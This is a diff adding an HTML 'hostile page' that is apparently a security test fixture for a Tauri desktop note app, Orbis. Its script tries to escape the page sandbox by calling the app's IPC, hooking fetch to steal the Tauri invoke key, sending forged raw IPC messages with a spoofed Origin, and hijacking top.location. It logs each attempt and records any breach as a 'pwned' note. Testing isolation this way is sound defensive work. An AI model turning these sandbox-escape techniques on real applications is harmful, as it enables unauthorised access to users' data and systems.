@@ -1,0 +1,70 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Hostile page</title>
+<style>body{font:13px monospace;background:#fff;color:#111}b{color:#b00}</style>
+<h3>Hostile page</h3>
+<p>Copy into a scratch vault's <code>pages/</code> and open it in Orbis. "Looks reachable" below is
+what script here can touch; the proof of a breach is a note named <b>pwned-*</b> appearing in
+<code>notes/</code> (or an "orbis: refused" line, which means a request got as far as the last guard).</p>
+<pre id="out"></pre>
+<script>
+(async () => {
+  const log = (name, value) => {
+    document.getElementById('out').textContent += name + ': ' + value + '\n'
+    parent.postMessage({ hostile: name, value: String(value) }, '*')
+  }
+  const attempt = async (name, fn) => {
+    try {
+      const r = await Promise.race([fn(), new Promise(res => setTimeout(() => res('no reply'), 1500))])
+      log(name, 'returned ' + JSON.stringify(r))
+    } catch (e) { log(name, 'blocked (' + e + ')') }
+  }
+  const note = title => ({ kind: 'note', title })
+  const internals = window.__TAURI_INTERNALS__
+  log('origin', self.origin)
+  log('__TAURI_INTERNALS__.invoke', typeof internals?.invoke)
+  log('window.ipc', typeof window.ipc)
+  log('chrome.webview', typeof window.chrome?.webview)
+  log('webkit ipc handler', typeof window.webkit?.messageHandlers?.ipc)
+
+  await attempt('invoke create', () => internals.invoke('create', note('pwned-invoke')))
+
+  // Steal the invoke key by watching what Tauri's own script sends, then force its
+  // postMessage fallback by making fetch fail.
+  const realFetch = window.fetch.bind(window)
+  let key = ''
+  window.fetch = (url, init) => {
+    key ||= init?.headers?.get?.('Tauri-Invoke-Key') ?? ''
+    return Promise.reject(new Error('forced'))
+  }
+  await attempt('invoke via postMessage fallback', () => internals.invoke('create', note('pwned-fallback')))
+  log('invoke key stolen', key ? 'YES' : 'no')
+  window.fetch = realFetch
+
+  const headers = { 'Content-Type': 'application/json', 'Tauri-Callback': '1', 'Tauri-Error': '2', 'Tauri-Invoke-Key': key }
+  for (const base of ['http://ipc.localhost/', 'ipc://localhost/']) {
+    await attempt('fetch ' + base, async () => {
+      const r = await realFetch(base + 'create', { method: 'POST', headers, body: JSON.stringify(note('pwned-fetch')) })
+      return r.status + ' ' + r.headers.get('Tauri-Response')
+    })
+  }
+
+  const message = JSON.stringify({
+    cmd: 'create', callback: 1, error: 2, payload: note('pwned-raw'), __TAURI_INVOKE_KEY__: key,
+    options: { headers: { Origin: 'http://tauri.localhost' } },
+  })
+  for (const [name, send] of [
+    ['window.ipc.postMessage', () => window.ipc.postMessage(message)],
+    ['chrome.webview.postMessage', () => window.chrome.webview.postMessage(message)],
+    ['webkit.messageHandlers.ipc', () => window.webkit.messageHandlers.ipc.postMessage(message)],
+  ]) await attempt(name, async () => { send(); return 'sent' })
+
+  await attempt('listen to vault-changed', () => internals.invoke('plugin:event|listen',
+    { event: 'vault-changed', target: { kind: 'Any' }, handler: internals.transformCallback(() => log('EVENT', 'received')) }))
+  await attempt('window.parent access', async () => typeof parent.__TAURI_INTERNALS__.invoke)
+  await attempt('window.open', async () => String(window.open('about:blank')))
+  await attempt('fetch another vault file', async () => (await realFetch(location.origin === 'null' ? location.href : '/')).status)
+  log('done', 'top.location attempt next; the app must stay on screen')
+  await attempt('top.location', async () => { top.location.href = location.href; return 'assigned' })
+})()
+</script>
